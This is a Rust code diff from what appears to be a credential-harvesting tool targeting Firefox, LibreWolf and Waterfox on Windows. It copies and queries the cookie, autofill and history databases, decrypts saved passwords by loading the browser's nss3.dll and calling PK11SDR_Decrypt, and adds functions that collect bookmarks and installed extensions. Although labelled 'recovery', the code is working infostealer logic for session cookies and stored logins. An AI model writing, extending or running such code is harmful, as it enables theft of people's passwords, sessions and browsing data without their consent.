@@ -1,6 +1,6 @@
 use anyhow::Result;
-use shared::models::recovery::{Autofill, Cookie, Credential, History};
-use super::utils::{safe_cleanup_sqlite, safe_copy_sqlite};
+use shared::models::recovery::{Autofill, Cookie, Credential, History, Bookmark, Extension};
+use super::utils::SqliteTempCopy;
 
 #[cfg(windows)]
 #[repr(C)]
@@ -20,15 +20,15 @@ pub fn extract_firefox_cookies(
     if !cookies_path.exists() {
         return Err(anyhow::anyhow!("cookies.sqlite not found"));
     }
-    let temp_db = format!(
-        "{}_{}_cookies_temp.sqlite",
-        std::env::temp_dir().to_string_lossy(),
+    let temp_db = std::env::temp_dir().join(format!(
+        "{}_cookies_temp.sqlite",
         browser_name.replace(" ", "_")
-    );
-    safe_copy_sqlite(&cookies_path.to_string_lossy(), &temp_db)?;
+    ));
+    
+    let temp_copy = SqliteTempCopy::new(&cookies_path.to_string_lossy(), temp_db)?;
     let mut cookies = Vec::new();
     {
-        let conn = rusqlite::Connection::open(&temp_db)?;
+        let conn = rusqlite::Connection::open(temp_copy.path())?;
         let mut stmt = conn.prepare(
             "SELECT host, name, value, path, expiry, isSecure, isHttpOnly FROM moz_cookies",
         )?;
@@ -55,7 +55,6 @@ pub fn extract_firefox_cookies(
             }
         }
     }
-    safe_cleanup_sqlite(&temp_db);
     Ok(cookies)
 }
 
@@ -69,15 +68,15 @@ pub fn extract_firefox_autofill(
     if !db_path.exists() {
         return Err(anyhow::anyhow!("Not found"));
     }
-    let temp_db = format!(
-        "{}_{}_form_temp.sqlite",
-        std::env::temp_dir().to_string_lossy(),
+    let temp_db = std::env::temp_dir().join(format!(
+        "{}_form_temp.sqlite",
         browser_name.replace(" ", "_")
-    );
-    safe_copy_sqlite(&db_path.to_string_lossy(), &temp_db)?;
+    ));
+    
+    let temp_copy = SqliteTempCopy::new(&db_path.to_string_lossy(), temp_db)?;
     let mut autofill = Vec::new();
     {
-        let conn = rusqlite::Connection::open(&temp_db)?;
+        let conn = rusqlite::Connection::open(temp_copy.path())?;
         let mut stmt = conn.prepare("SELECT fieldname, value FROM moz_formhistory")?;
         let mut rows = stmt.query([])?;
         while let Some(row) = rows.next()? {
@@ -92,7 +91,6 @@ pub fn extract_firefox_autofill(
             }
         }
     }
-    safe_cleanup_sqlite(&temp_db);
     Ok(autofill)
 }
 
@@ -106,15 +104,15 @@ pub fn extract_firefox_history(
     if !db_path.exists() {
         return Err(anyhow::anyhow!("Not found"));
     }
-    let temp_db = format!(
-        "{}_{}_places_temp.sqlite",
-        std::env::temp_dir().to_string_lossy(),
+    let temp_db = std::env::temp_dir().join(format!(
+        "{}_places_temp.sqlite",
         browser_name.replace(" ", "_")
-    );
-    safe_copy_sqlite(&db_path.to_string_lossy(), &temp_db)?;
+    ));
+    
+    let temp_copy = SqliteTempCopy::new(&db_path.to_string_lossy(), temp_db)?;
     let mut history = Vec::new();
     {
-        let conn = rusqlite::Connection::open(&temp_db)?;
+        let conn = rusqlite::Connection::open(temp_copy.path())?;
         let mut stmt = conn.prepare(
             "SELECT url, title, visit_count FROM moz_places ORDER BY visit_count DESC LIMIT 500",
         )?;
@@ -133,8 +131,90 @@ pub fn extract_firefox_history(
             }
         }
     }
-    safe_cleanup_sqlite(&temp_db);
     Ok(history)
+}
+
+#[cfg(windows)]
+unsafe extern "system" {
+    fn SetDllDirectoryW(lpPathName: *const u16) -> i32;
+}
+
+#[cfg(windows)]
+fn set_dll_directory(path: &std::path::Path) {
+    use std::os::windows::ffi::OsStrExt;
+    let path_wide: Vec<u16> = path
+        .as_os_str()
+        .encode_wide()
+        .chain(std::iter::once(0))
+        .collect();
+    unsafe {
+        let _ = SetDllDirectoryW(path_wide.as_ptr());
+    }
+}
+
+#[cfg(windows)]
+fn reset_dll_directory() {
+    unsafe {
+        let _ = SetDllDirectoryW(std::ptr::null());
+    }
+}
+
+#[cfg(windows)]
+struct NssGuard {
+    _mozglue: Option<libloading::Library>,
+    lib: libloading::Library,
+    initialized: bool,
+}
+
+#[cfg(windows)]
+impl NssGuard {
+    unsafe fn new(mozglue_path: &std::path::Path, nss3_path: &std::path::Path, profile_path: &str) -> Result<Self, anyhow::Error> {
+        let browser_dir = nss3_path.parent().ok_or_else(|| anyhow::anyhow!("Failed to get browser directory parent path"))?;
+        set_dll_directory(browser_dir);
+
+        let mozglue = unsafe { libloading::Library::new(mozglue_path).ok() };
+        let lib = unsafe {
+            libloading::Library::new(nss3_path).map_err(|e| {
+                reset_dll_directory();
+                anyhow::anyhow!("Failed to load nss3.dll: {}", e)
+            })?
+        };
+
+        reset_dll_directory();
+
+        let nss_init: libloading::Symbol<unsafe extern "C" fn(*const std::ffi::c_char) -> i32> = unsafe {
+            lib.get(b"NSS_Init")
+                .map_err(|e| anyhow::anyhow!("NSS_Init not found: {}", e))?
+        };
+
+        let profile_cstr = std::ffi::CString::new(profile_path.to_string())?;
+        if unsafe { nss_init(profile_cstr.as_ptr()) } != 0 {
+            tracing::warn!("NSS_Init failed for profile {} (likely a Master Password is set)", profile_path);
+            return Err(anyhow::anyhow!(
+                "NSS_Init failed (profile might have a Master Password set)"
+            ));
+        }
+
+        Ok(Self {
+            _mozglue: mozglue,
+            lib,
+            initialized: true,
+        })
+    }
+
+}
+
+#[cfg(windows)]
+impl Drop for NssGuard {
+    fn drop(&mut self) {
+        if self.initialized {
+            unsafe {
+                if let Ok(nss_shutdown) = self.lib.get::<unsafe extern "C" fn() -> i32>(b"NSS_Shutdown") {
+                    let _ = nss_shutdown();
+                }
+            }
+        }
+    }
 }
 
 #[cfg(windows)]
@@ -143,9 +223,8 @@ pub fn decrypt_firefox_credentials(
     browser_name: &str,
 ) -> Result<Vec<Credential>, anyhow::Error> {
     use base64::{Engine as _, engine::general_purpose::STANDARD};
-    use libloading::{Library, Symbol};
+    use libloading::Symbol;
     use serde_json::Value;
-    use std::ffi::CString;
     use std::fs;
     use std::path::Path;
 
@@ -158,44 +237,62 @@ pub fn decrypt_firefox_credentials(
         use winreg::RegKey;
         use winreg::enums::*;
 
-        let hklm = RegKey::predef(HKEY_LOCAL_MACHINE);
         let key_path = match browser {
-            "Firefox" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\firefox.exe",
-            "LibreWolf" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\librewolf.exe",
-            "Waterfox" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\waterfox.exe",
+            _ if browser.contains("Firefox") => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\firefox.exe",
+            _ if browser.contains("LibreWolf") => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\librewolf.exe",
+            _ if browser.contains("Waterfox") => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\waterfox.exe",
             _ => return None,
         };
 
-        if let Ok(key) = hklm.open_subkey(key_path) {
-            if let Ok(path) = key.get_value::<String, _>("Path") {
-                return Some(path);
-            }
-            if let Ok(default_val) = key.get_value::<String, _>("") {
-                if let Some(parent) = Path::new(&default_val).parent() {
-                    return Some(parent.to_string_lossy().to_string());
+        let roots = vec![
+            RegKey::predef(HKEY_CURRENT_USER),
+            RegKey::predef(HKEY_LOCAL_MACHINE),
+        ];
+
+        for root in roots {
+            if let Ok(key) = root.open_subkey(key_path) {
+                if let Ok(path) = key.get_value::<String, _>("Path") {
+                    return Some(path);
+                }
+                if let Ok(default_val) = key.get_value::<String, _>("") {
+                    if let Some(parent) = Path::new(&default_val).parent() {
+                        return Some(parent.to_string_lossy().to_string());
+                    }
                 }
             }
         }
 
-        let paths = match browser {
-            "Firefox" => vec![
-                "C:\\Program Files\\Mozilla Firefox",
-                "C:\\Program Files (x86)\\Mozilla Firefox",
-            ],
-            "LibreWolf" => vec![
-                "C:\\Program Files\\LibreWolf",
-                "C:\\Program Files (x86)\\LibreWolf",
-            ],
-            "Waterfox" => vec![
-                "C:\\Program Files\\Waterfox",
-                "C:\\Program Files (x86)\\Waterfox",
-            ],
-            _ => vec![],
-        };
+        let mut paths = Vec::new();
+        let local_appdata = std::env::var("LOCALAPPDATA").unwrap_or_default();
+
+        match browser {
+            _ if browser.contains("Firefox") => {
+                paths.push("C:\\Program Files\\Mozilla Firefox".to_string());
+                paths.push("C:\\Program Files (x86)\\Mozilla Firefox".to_string());
+                if !local_appdata.is_empty() {
+                    paths.push(format!("{}\\Mozilla Firefox", local_appdata));
+                }
+            }
+            _ if browser.contains("LibreWolf") => {
+                paths.push("C:\\Program Files\\LibreWolf".to_string());
+                paths.push("C:\\Program Files (x86)\\LibreWolf".to_string());
+                if !local_appdata.is_empty() {
+                    paths.push(format!("{}\\LibreWolf", local_appdata));
+                }
+            }
+            _ if browser.contains("Waterfox") => {
+                paths.push("C:\\Program Files\\Waterfox".to_string());
+                paths.push("C:\\Program Files (x86)\\Waterfox".to_string());
+                if !local_appdata.is_empty() {
+                    paths.push(format!("{}\\Waterfox", local_appdata));
+                }
+            }
+            _ => {}
+        }
 
         for p in paths {
-            if Path::new(p).exists() {
-                return Some(p.to_string());
+            if Path::new(&p).exists() {
+                return Some(p);
             }
         }
         None
@@ -207,31 +304,14 @@ pub fn decrypt_firefox_credentials(
     let mozglue_path = Path::new(&browser_dir).join("mozglue.dll");
     let nss3_path = Path::new(&browser_dir).join("nss3.dll");
 
-    let _mozglue = unsafe { Library::new(mozglue_path) };
-    let lib = unsafe {
-        Library::new(&nss3_path).map_err(|e| anyhow::anyhow!("Failed to load nss3.dll: {}", e))?
-    };
-
     unsafe {
-        let nss_init: Symbol<unsafe extern "C" fn(*const std::ffi::c_char) -> i32> = lib
-            .get(b"NSS_Init")
-            .map_err(|e| anyhow::anyhow!("NSS_Init not found: {}", e))?;
-
-        let profile_cstr = CString::new(profile_path.to_string())?;
-        if nss_init(profile_cstr.as_ptr()) != 0 {
-            return Err(anyhow::anyhow!(
-                "NSS_Init failed (profile might have a Master Password set)"
-            ));
-        }
+        let nss_guard = NssGuard::new(&mozglue_path, &nss3_path, profile_path)?;
 
         let pk11sdr_decrypt: Symbol<
             unsafe extern "C" fn(*mut SECItem, *mut SECItem, *mut std::ffi::c_void) -> i32,
-        > = lib
+        > = nss_guard.lib
             .get(b"PK11SDR_Decrypt")
             .map_err(|e| anyhow::anyhow!("PK11SDR_Decrypt not found: {}", e))?;
-        let nss_shutdown: Symbol<unsafe extern "C" fn() -> i32> = lib
-            .get(b"NSS_Shutdown")
-            .map_err(|e| anyhow::anyhow!("NSS_Shutdown not found: {}", e))?;
 
         let content = fs::read_to_string(&logins_path)?;
         let json: Value = serde_json::from_str(&content)?;
@@ -300,8 +380,97 @@ pub fn decrypt_firefox_credentials(
             }
         }
 
-        nss_shutdown();
-
         Ok(creds)
     }
 }
+
+#[cfg(windows)]
+pub fn extract_firefox_bookmarks(
+    profile_path: &str,
+    browser_name: &str,
+) -> Result<Vec<Bookmark>, anyhow::Error> {
+    use std::path::Path;
+    let db_path = Path::new(profile_path).join("places.sqlite");
+    if !db_path.exists() {
+        return Err(anyhow::anyhow!("places.sqlite not found"));
+    }
+    let temp_db = std::env::temp_dir().join(format!(
+        "{}_bookmarks_temp.sqlite",
+        browser_name.replace(" ", "_")
+    ));
+    
+    let temp_copy = SqliteTempCopy::new(&db_path.to_string_lossy(), temp_db)?;
+    let mut bookmarks = Vec::new();
+    {
+        let conn = rusqlite::Connection::open(temp_copy.path())?;
+        let mut stmt = conn.prepare(
+            "SELECT moz_places.url, moz_bookmarks.title \
+             FROM moz_bookmarks \
+             JOIN moz_places ON moz_bookmarks.fk = moz_places.id \
+             WHERE moz_bookmarks.type = 1 AND moz_places.url IS NOT NULL",
+        )?;
+        let mut rows = stmt.query([])?;
+        while let Some(row) = rows.next()? {
+            let url: String = row.get(0).unwrap_or_default();
+            let title: Option<String> = row.get(1).unwrap_or_default();
+            let name = title.unwrap_or_default();
+            
+            if !url.is_empty() {
+                bookmarks.push(Bookmark {
+                    browser: browser_name.to_string(),
+                    name,
+                    url,
+                });
+            }
+        }
+    }
+    Ok(bookmarks)
+}
+
+#[cfg(windows)]
+pub fn extract_firefox_extensions(
+    profile_path: &str,
+    browser_name: &str,
+) -> Result<Vec<Extension>, anyhow::Error> {
+    use std::path::Path;
+    use serde_json::Value;
+
+    let extensions_path = Path::new(profile_path).join("extensions.json");
+    if !extensions_path.exists() {
+        return Err(anyhow::anyhow!("extensions.json not found"));
+    }
+
+    let content = std::fs::read_to_string(extensions_path)?;
+    let json: Value = serde_json::from_str(&content)?;
+    
+    let mut extensions = Vec::new();
+    
+    if let Some(addons) = json["addons"].as_array() {
+        for addon in addons {
+            let default_locale = addon.get("defaultLocale").and_then(|v| v.as_object());
+            let name = default_locale.and_then(|l| l.get("name")).and_then(|v| v.as_str())
+                .or_else(|| addon.get("name").and_then(|v| v.as_str()))
+                .unwrap_or_default()
+                .to_string();
+                
+            let version = addon.get("version").and_then(|v| v.as_str()).unwrap_or_default().to_string();
+            
+            let description = default_locale.and_then(|l| l.get("description")).and_then(|v| v.as_str())
+                .or_else(|| addon.get("description").and_then(|v| v.as_str()))
+                .unwrap_or_default()
+                .to_string();
+            
+            if !name.is_empty() {
+                extensions.push(Extension {
+                    browser: browser_name.to_string(),
+                    name,
+                    version,
+                    description,
+                });
+            }
+        }
+    }
+    
+    Ok(extensions)
+}
+
